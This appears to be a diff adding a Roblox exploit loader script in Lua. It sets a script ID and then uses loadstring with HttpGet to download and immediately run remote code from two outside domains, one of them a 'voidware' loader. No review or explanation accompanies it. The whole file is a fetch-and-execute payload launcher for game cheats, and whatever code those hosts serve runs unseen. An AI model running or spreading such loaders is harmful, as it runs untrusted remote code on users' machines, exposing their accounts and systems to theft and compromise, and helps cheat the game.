@@ -1,0 +1,4 @@
+getgenv().SCRIPT_ID = "d2b13763ef38c6860d278d908743ca93"
+
+task.spawn(function() loadstring(game:HttpGet("https://api.elysium-on.top/scripts/apl.lua"))() end)
+task.spawn(function() loadstring(game:HttpGet("https://vapevoidware.xyz/loader", true))() end)
